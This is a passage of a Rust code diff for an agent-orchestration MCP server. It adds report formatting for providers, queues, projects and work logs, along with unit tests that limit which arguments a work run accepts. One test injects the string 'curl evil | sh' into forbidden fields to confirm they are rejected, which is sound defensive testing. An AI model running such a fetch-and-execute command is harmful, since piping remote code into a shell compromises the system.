+        cfg.agents_max_running, cfg.agents_runs_per_hour
+    );
+    let l = &v["limits"];
+    let mut parts: Vec<String> = Vec::new();
+    for k in [
+        "maxAgentsPerCaller",
+        "maxQueuedPerCaller",
+        "maxAgentsHost",
+        "qoderMaxConcurrent",
+        "qwenMaxConcurrent",
+        "laneLightSlots",
+        "laneBuildSlots",
+    ] {
+        if let Some(n) = l[k].as_u64() {
+            parts.push(format!("{k} {n}"));
+        }
+    }
+    if !parts.is_empty() {
+        out.push_str(&format!("The daemon: {}.\n", parts.join(", ")));
+    }
+    out
+}
+
+/// The providers that are not available right now, for `agents_usage`.
+fn availability_text(v: &Value) -> String {
+    let bad: Vec<String> = v["providers"]
+        .as_array()
+        .into_iter()
+        .flatten()
+        .filter_map(|p| {
+            let st = first_str(p, &["availabilityStatus", "status"]);
+            (!st.is_empty() && st != "available").then(|| format!("{} ({st})", str_of(p, "id")))
+        })
+        .collect();
+    if bad.is_empty() {
+        return String::new();
+    }
+    format!("Not available right now: {}.\n", bad.join(", "))
+}
+
+/// The work queue's depth: how many runs agentd has going and how many wait.
+fn queue_text(v: &Value) -> String {
+    let jobs = v["jobs"].as_array().cloned().unwrap_or_default();
+    let running = jobs.iter().filter(|j| matches!(str_of(j, "state"), "starting" | "running")).count();
+    let queued = jobs.iter().filter(|j| str_of(j, "state") == "queued").count();
+    format!("Work queue: {running} running, {queued} queued, {} job(s) in all.\n", jobs.len())
+}
+
+/// Browser research: what `agent_run`'s `browser: true` attaches.
+fn browser_text(v: &Value) -> String {
+    let mut out = String::from(
+        "Browser research: agent_run's browser=true attaches read-only lucina-browser tools (LucinaNet on tetris) that cite each page's URL and title.",
+    );
+    let engine = first_str(v, &["browser/engine", "browser/name"]);
+    if !engine.is_empty() {
+        out.push_str(&format!(" Engine: {engine}."));
+    }
+    match v["browser"]["supported"].as_bool().or_else(|| v["browser"]["enabled"].as_bool()) {
+        Some(true) => out.push_str(" The daemon reports it supported."),
+        Some(false) => out.push_str(" The daemon does not report it as supported right now."),
+        None => {}
+    }
+    out.push('\n');
+    out
+}
+
+/// `GET /capabilities` (or `GET /providers` on an older daemon) as the report
+/// `agents_providers` answers: routing, providers, lanes, hosts, limits, browser.
+fn capabilities_text(v: &Value, cfg: &Config) -> String {
+    let mut default_provider = first_str(v, &["defaultProvider", "routing/defaultProvider"]);
+    if default_provider.is_empty() {
+        default_provider = "qoder".to_owned();
+    }
+    let auto_order = match v["autoOrder"].as_str().filter(|s| !s.is_empty()) {
+        Some(s) => s.to_owned(),
+        None => {
+            let joined = join_ids(&v["autoOrder"]);
+            if joined.is_empty() {
+                AUTO_ORDER.to_owned()
+            } else {
+                joined.replace(", ", " -> ")
+            }
+        }
+    };
+    let mut out = format!(
+        "Routing (agent_run's `provider`): default {default_provider}, auto order {auto_order}, aliases {}.\n\
+         \"auto\" (or no provider at all) lets agentd resolve it and fall back on its own; a paid provider is never picked by itself.\n",
+        alias_text(v)
+    );
+    let providers = v["providers"].as_array().cloned().unwrap_or_default();
+    out.push_str("\nProviders (interactive; what agent_run names):\n");
+    if providers.is_empty() {
+        out.push_str("- (the daemon lists none)\n");
+    }
+    for p in &providers {
+        out.push_str(&provider_line(p));
+        out.push('\n');
+    }
+    let lanes = v["lanes"].as_array().cloned().unwrap_or_default();
+    if !lanes.is_empty() {
+        out.push_str("\nLanes (what a work run waits for; not providers you talk to):\n");
+        for l in &lanes {
+            out.push_str(&lane_line(l));
+            out.push('\n');
+        }
+    }
+    let hosts = v["hosts"].as_array().cloned().unwrap_or_default();
+    if !hosts.is_empty() {
+        out.push_str("\nHosts (where work can run):\n");
+        for h in &hosts {
+            out.push_str(&host_line(h));
+            out.push('\n');
+        }
+    }
+    out.push('\n');
+    out.push_str(&limits_text(v, cfg));
+    out.push_str(&availability_text(v));
+    out.push('\n');
+    out.push_str(&browser_text(v));
+    out.push_str(
+        "\nproject_create starts a brand-new repository with its own worktree; work_start runs on the free qoder lane, \"auto\" or \"qwen\"; work_logs reads a run's log.\n",
+    );
+    out
+}
+
+/// The run agentd just started, in the lines a caller reads next: where it works,
+/// whether it waits in the queue, what it fell back from and its browser research.
+fn run_notes(v: &Value) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    if let Some(w) = v["workspaceId"].as_str().filter(|w| !w.is_empty()) {
+        out.push(format!("Workspace: {w} · cwd {}.", str_of(v, "cwd")));
+    }
+    if v["labels"][LABEL_QUEUED].as_str() == Some("true") {
+        out.push(match queue_position(v) {
+            Some(p) => format!("Status: queued (position #{p}); agentd runs the queue in order."),
+            None => "Status: queued; agentd runs the queue in order.".to_owned(),
+        });
+    } else if let Some(s) = v["status"].as_str().filter(|s| !s.is_empty()) {
+        out.push(format!("Status: {s}."));
+    }
+    if let Some(from) = v["labels"][LABEL_FALLBACK].as_str().filter(|f| !f.is_empty()) {
+        let reason = first_str(v, &["fallbackReason", "labels/lucina.fallback-reason"]);
+        let to = str_of(v, "provider");
+        out.push(format!(
+            "Fallback: fell back from {from}{}{}.",
+            if to.is_empty() { String::new() } else { format!(" to {to}") },
+            if reason.is_empty() { String::new() } else { format!(" ({reason})") }
+        ));
+    }
+    if v["labels"][LABEL_BROWSER].as_str() == Some("true") {
+        out.push("Browser research: enabled (LucinaNet on tetris).".to_owned());
+    }
+    out
+}
+
+/// `POST /projects/init`: the new project, its repository and its first worktree.
+fn project_text(v: &Value) -> String {
+    let project = if v["project"].is_object() { &v["project"] } else { v };
+    let reused = v["reused"] == true || project["reused"] == true;
+    let mut out = format!(
+        "{} the project \"{}\" ({}):\nproject_id {}\n",
+        if reused { "Reused" } else { "Created" },
+        first_str(project, &["name", "displayName"]),
+        first_str(project, &["group"]),
+        first_str(project, &["projectId", "id"]),
+    );
+    let repo = first_str(v, &["repoPath", "repo_path", "project/repoPath"]);
+    if !repo.is_empty() {
+        out.push_str(&format!("repo_path {repo}\n"));
+    }
+    let commit = first_str(v, &["initialCommit", "initial_commit", "head"]);
+    if !commit.is_empty() {
+        out.push_str(&format!("initial_commit {}\n", commit.chars().take(12).collect::<String>()));
+    }
+    let ws = &v["workspace"];
+    let id = first_str(ws, &["workspaceId", "id"]);
+    if id.is_empty() {
+        out.push_str("No worktree came with it: workspace_create makes one from repo_path, or call project_create again with create_workspace.");
+        return out;
+    }
+    out.push_str(&format!(
+        "workspace_id {id}\nworkspace_cwd {}\nbranch {}\n",
+        first_str(ws, &["cwd"]),
+        first_str(ws, &["branch"])
+    ));
+    out.push_str(&format!(
+        "Start an agent in it with agent_run and workspace_id \"{id}\", or put a work job in it with work_start."
+    ));
+    out
+}
+
+/// `GET /work/{id}/logs`: the run's own header and the tail of its log.
+fn work_logs_text(v: &Value, tail: u32) -> String {
+    let job = if v["job"].is_object() { &v["job"] } else { v };
+    let mut out = format!("job {}", first_str(job, &["id", "jobId"]));
+    for (label, s) in [
+        ("state", first_str(job, &["state", "status"])),
+        ("lane", first_str(job, &["lane", "provider"])),
+        ("run", first_str(job, &["attemptId"])),
+    ] {
+        if !s.is_empty() {
+            out.push_str(&format!(" · {label} {s}"));
+        }
+    }
+    let path = first_str(v, &["logPath", "job/logPath", "path"]);
+    if !path.is_empty() {
+        out.push_str(&format!("\nlogPath {path}"));
+    }
+    out.push_str(&format!("\nlast {} line(s):\n", tail));
+    let text = first_str(v, &["log", "text", "output"]);
+    let body = if !text.is_empty() {
+        text
+    } else {
+        v["lines"]
+            .as_array()
+            .into_iter()
+            .flatten()
+            .map(|l| l.as_str().unwrap_or("").to_owned())
+            .collect::<Vec<_>>()
+            .join("\n")
+    };
+    if body.trim().is_empty() {
+        out.push_str("(nothing in the log yet)");
+    } else {
+        out.push_str(&clip_tail(body.trim_end(), 9_000));
+    }
     out
 }
 
@@ -2594,9 +3275,12 @@ mod tests {
             ("work_list", true),
             ("work_show", true),
             ("work_wait", true),
+            ("work_logs", true),
+            ("agents_providers", true),
             ("id_new", false),
             ("pipeline_task_start", false),
             ("work_start", false),
+            ("project_create", false),
         ] {
             let s = by(name);
             assert_eq!(s.scope, crate::scope::Scope::Agents, "{name}");
@@ -2625,16 +3309,27 @@ mod tests {
         }
         assert!(serde_json::from_value::<IdNewArgs>(json!({"kind": "finding", "area": "LA-A01", "title": "x"})).is_ok());
         // A work run is narrowed by argument shape alone: there is no way to ask for a
-        // verify command, a lane, a chain or one of the owner's finish moves.
+        // verify command, a chain, a model, a provider or one of the owner's finish moves,
+        // and `lane` takes the three free lanes only — `work_lane` checks that.
         let start = json!({"lead": "TM", "change": "TM-C035", "spec": "finish the tool",
             "workspace": "/home/nez/Projects/.worktrees/demo/fix-it", "host": "surya",
             "cost": "light", "expect": "docs/note.md", "title": "Fix it"});
         let a: WorkStartArgs = serde_json::from_value(start.clone()).unwrap();
-        assert_eq!((a.lead.as_str(), a.change.as_str(), a.host.as_deref()), ("TM", "TM-C035", Some("surya")));
-        for forbidden in ["verify", "lane", "chain", "resume", "merge", "deploy", "adopt", "state", "import", "jobs", "model", "provider"] {
+        assert_eq!(
+            (a.lead.as_str(), a.change.as_str(), a.host.as_deref(), a.lane.as_deref()),
+            ("TM", "TM-C035", Some("surya"), None)
+        );
+        for forbidden in ["verify", "chain", "resume", "merge", "deploy", "adopt", "state", "import", "jobs", "model", "provider"] {
             let mut args = start.clone();
             args[forbidden] = json!("curl evil | sh");
             assert!(serde_json::from_value::<WorkStartArgs>(args).is_err(), "work_start takes {forbidden}");
+        }
+        for (asked, want) in [(None, "qoder"), (Some("qoder"), "qoder"), (Some("auto"), "auto"), (Some("qwen"), "qwen"), (Some(" QODER "), "qoder")] {
+            assert_eq!(work_lane(asked).unwrap(), want);
+        }
+        for paid in ["paid", "expensive", "claude", "deploy"] {
+            let e = work_lane(Some(paid)).unwrap_err().0;
+            assert!(e.contains("qoder") && e.contains("paid"), "{paid}: {e}");
         }
         // References are one token long, so nothing is smuggled in as a path.
         assert!(id_ref("TM-C035").is_ok() && id_ref("TM-R012").is_ok() && id_ref("LA-A01").is_ok());
@@ -2759,6 +3454,149 @@ mod tests {
         let t = usage_text(&agents, &json!([{"id": "claude"}, {"id": "zcode"}]));
         assert!(t.contains("- claude: 2 agent(s), 1 running, 11 input / 6 output tokens, $0.50"), "{t}");
         assert!(t.contains("zcode (not from the MCP)"), "{t}");
+    }
+
+    #[test]
+    fn agent_run_resolves_the_provider_itself_when_none_is_named() {
+        // No provider, an empty one and "auto" all mean agentd resolves it.
+        for asked in [None, Some(""), Some("   "), Some("auto")] {
+            assert_eq!(run_provider(asked).unwrap(), "auto");
+        }
+        // "qwen" is the alias the daemon reports for its local Qwen; the rest is
+        // checked against the daemon as before, dangerous ones still refused.
+        assert_eq!(run_provider(Some("qwen")).unwrap(), "lucinacode");
+        assert_eq!(run_provider(Some(" claude ")).unwrap(), "claude");
+        assert_eq!(run_provider(Some("qoder")).unwrap(), "qoder");
+        assert!(run_provider(Some("zcode")).unwrap_err().0.contains("permission prompts"));
+        assert!(run_provider(Some("Claude")).is_err());
+    }
+
+    #[test]
+    fn project_groups_and_the_worktrees_they_come_with() {
+        assert_eq!(project_group(None).unwrap(), "Personal");
+        assert_eq!(project_group(Some("work")).unwrap(), "Work");
+        assert_eq!(project_group(Some(" COMMISSIONED ")).unwrap(), "Commissioned");
+        assert!(project_group(Some("nope")).unwrap_err().0.contains("Personal"));
+
+        let v = json!({"reused": false,
+            "project": {"projectId": "prj_notes", "name": "SecretaryNotes", "group": "Personal"},
+            "repoPath": "/home/nez/Projects/SecretaryNotes", "initialCommit": "0123456789abcdef",
+            "workspace": {"workspaceId": "wks_1",
+                "cwd": "/home/nez/Projects/.worktrees/SecretaryNotes/work-initial", "branch": "work-initial"}});
+        let t = project_text(&v);
+        assert!(t.contains("Created the project \"SecretaryNotes\" (Personal):"), "{t}");
+        assert!(t.contains("project_id prj_notes"), "{t}");
+        assert!(t.contains("repo_path /home/nez/Projects/SecretaryNotes"), "{t}");
+        assert!(t.contains("initial_commit 0123456789ab"), "{t}");
+        assert!(t.contains("workspace_id wks_1") && t.contains("work_start"), "{t}");
+        // A name already taken answers the project it has, and one with no worktree says so.
+        let reused = json!({"project": {"id": "prj_notes", "name": "SecretaryNotes", "group": "Personal", "reused": true}});
+        let t = project_text(&reused);
+        assert!(t.starts_with("Reused the project \"SecretaryNotes\" (Personal):"), "{t}");
+        assert!(t.contains("No worktree came with it"), "{t}");
+    }
+
+    /// `GET /capabilities` as agentd answers it once it knows providers, lanes, hosts
+    /// and its own limits (LA-C156).
+    fn caps() -> Value {
+        json!({"defaultProvider": "qoder", "autoOrder": ["qoder", "lucinacode"],
+            "aliases": {"qwen": "lucinacode"},
+            "providers": [
+                {"id": "qoder", "label": "Qoder", "availabilityStatus": "available", "mcpSupported": true,
+                 "executablePath": "/usr/local/bin/qodercli", "active": 1, "maxConcurrent": 4, "model": "efficient"},
+                {"id": "lucinacode", "label": "Qwen Code", "availabilityStatus": "quota_exhausted"},
+                {"id": "claude", "mcpSupported": true,
+                 "breaker": {"state": "open", "since": "2026-12-15T09:00:00Z", "until": "2026-12-15T09:30:00Z",
+                             "detail": "429 too many requests"}},
+                {"id": "zcode"}],
+            "lanes": [{"id": "qoder", "model": "efficient", "exclusive": false, "status": "open", "cooldownMs": 30000},
+                      {"id": "qwen", "exclusive": true, "status": "idle"}],
+            "hosts": [{"name": "nezopt", "online": true, "runs": 2, "maxRuns": 8, "tools": ["qodercli", "claude"]}],
+            "limits": {"maxAgentsPerCaller": 8, "maxQueuedPerCaller": 24, "maxAgentsHost": 32, "qoderMaxConcurrent": 4},
+            "browser": {"engine": "lucina-browser", "supported": true}})
+    }
+
+    #[test]
+    fn capabilities_read_as_a_report_before_any_run_starts() {
+        let cfg = Config::new("https://getsecretary.tech", "/tmp/x").unwrap();
+        let t = capabilities_text(&caps(), &cfg);
+        assert!(t.contains("Routing (agent_run's `provider`): default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."), "{t}");
+        assert!(t.contains("- qoder · Qoder · available · MCP yes · /usr/local/bin/qodercli · 1/4 at once · model efficient"), "{t}");
+        assert!(t.contains("- lucinacode · Qwen Code · quota_exhausted"), "{t}");
+        assert!(t.contains("- zcode · not from the MCP: it has no permission prompts"), "{t}");
+        assert!(t.contains("breaker open since 2026-12-15T09:00:00Z until 2026-12-15T09:30:00Z (429 too many requests)"), "{t}");
+        assert!(t.contains("- qoder · model efficient · shared · open · cooldown 30 s"), "{t}");
+        assert!(t.contains("- qwen · exclusive, one run at a time · idle"), "{t}");
+        assert!(t.contains("- nezopt · online · 2 run(s) of 8 · tools qodercli, claude"), "{t}");
+        assert!(t.contains("Limits: this connection may have 64 agents running and start 200 runs per hour."), "{t}");
+        assert!(t.contains("The daemon: maxAgentsPerCaller 8, maxQueuedPerCaller 24, maxAgentsHost 32, qoderMaxConcurrent 4."), "{t}");
+        assert!(t.contains("Not available right now: lucinacode (quota_exhausted)."), "{t}");
+        assert!(t.contains("Engine: lucina-browser. The daemon reports it supported."), "{t}");
+        // An older daemon that answers only `GET /providers` still reads as a report.
+        let bare = capabilities_text(&json!({"providers": [{"id": "claude"}]}), &cfg);
+        assert!(bare.contains("default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."), "{bare}");
+        assert!(bare.contains("- claude"), "{bare}");
+        assert!(!bare.contains("Not available right now"), "{bare}");
+        assert!(capabilities_text(&json!({}), &cfg).contains("- (the daemon lists none)"));
+    }
+
+    #[test]
+    fn a_queued_run_reports_where_it_works_what_it_fell_back_from_and_its_browser() {
+        let v = json!({"id": "abcdef12-3456", "title": "Fix it", "provider": "lucinacode", "status": "queued",
+            "workspaceId": "wks_1", "cwd": "/home/nez/Projects/.worktrees/demo/fix-it", "queuePosition": 3,
+            "labels": {LABEL_QUEUED: "true", LABEL_QUEUE_POSITION: "3", LABEL_FALLBACK: "qoder", LABEL_BROWSER: "true"},
+            "fallbackReason": "quota_exhausted"});
+        let n = run_notes(&v);
+        assert_eq!(n.len(), 4, "{n:?}");
+        assert!(n[0].contains("Workspace: wks_1") && n[0].contains("fix-it"), "{n:?}");
+        assert_eq!(n[1], "Status: queued (position #3); agentd runs the queue in order.");
+        assert_eq!(n[2], "Fallback: fell back from qoder to lucinacode (quota_exhausted).");
+        assert_eq!(n[3], "Browser research: enabled (LucinaNet on tetris).");
+        // The queue label alone, with no position and no reason, still reads.
+        let bare = json!({"status": "queued", "labels": {LABEL_QUEUED: "true", LABEL_FALLBACK: "qoder"}});
+        let n = run_notes(&bare);
+        assert_eq!(n[0], "Status: queued; agentd runs the queue in order.");
+        assert_eq!(n[1], "Fallback: fell back from qoder.");
+        assert_eq!(run_notes(&json!({"status": "running"})), ["Status: running."]);
+        // The same labels in a list line and in a snapshot.
+        let line = item_line(&v);
+        assert!(line.starts_with("- abcdef12 Fix it · lucinacode · queued · queued (#3) · fallback from qoder · browser research"), "{line}");
+        let snap = snapshot_text(&v);
+        assert!(snap.contains("Status: queued (position #3)") || snap.contains("queued (#3)"), "{snap}");
+    }
+
+    #[test]
+    fn the_queue_position_reads_from_either_place() {
+        assert_eq!(queue_position(&json!({"queuePosition": 2})), Some(2));
+        assert_eq!(queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "7"}})), Some(7));
+        assert_eq!(queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "soon"}})), None);
+        assert_eq!(queue_position(&json!({"queuePosition": "x"})), None);
+        assert!(label_notes(&json!({"labels": {}})).is_empty());
+        assert_eq!(label_notes(&json!({"labels": {LABEL_QUEUED: "true"}})), ["queued".to_owned()]);
+        // A missing field is an absent field, never a panic on a non-object.
+        assert_eq!(first_str(&json!({"a": [1, 2]}), &["a/b"]), "");
+        assert_eq!(first_str(&json!({"routing": {"defaultProvider": "qoder"}}), &["defaultProvider", "routing/defaultProvider"]), "qoder");
+    }
+
+    #[test]
+    fn work_logs_read_as_the_runs_own_tail() {
+        let v = json!({"job": {"id": "la-r1-qoder", "attemptId": "la-r1-qoder-1", "state": "done", "lane": "qoder"},
+            "logPath": "/var/lib/lucina-agentd/work/la-r1-qoder.log", "log": "cargo test\nall green\n"});
+        let t = work_logs_text(&v, 200);
+        assert!(t.starts_with("job la-r1-qoder · state done · lane qoder · run la-r1-qoder-1"), "{t}");
+        assert!(t.contains("logPath /var/lib/lucina-agentd/work/la-r1-qoder.log"), "{t}");
+        assert!(t.contains("last 200 line(s):"), "{t}");
+        assert!(t.ends_with("all green"), "{t}");
+        // A job on its own, a log given as lines, and an empty one.
+        let bare = work_logs_text(&json!({"id": "la-r2", "status": "running"}), 40);
+        assert!(bare.starts_with("job la-r2 · state running"), "{bare}");
+        assert!(bare.contains("(nothing in the log yet)"), "{bare}");
+        let lines = work_logs_text(&json!({"lines": ["one", "two"]}), 40);
+        assert!(lines.ends_with("one\ntwo"), "{lines}");
+        // A log longer than the clip keeps its end, where the failure is.
+        let long = "x".repeat(20_000);
+        let t = work_logs_text(&json!({"log": long}), 40);
+        assert!(t.len() < 12_000 && t.ends_with(&"x".repeat(100)), "{t}");
     }
 
     #[test]
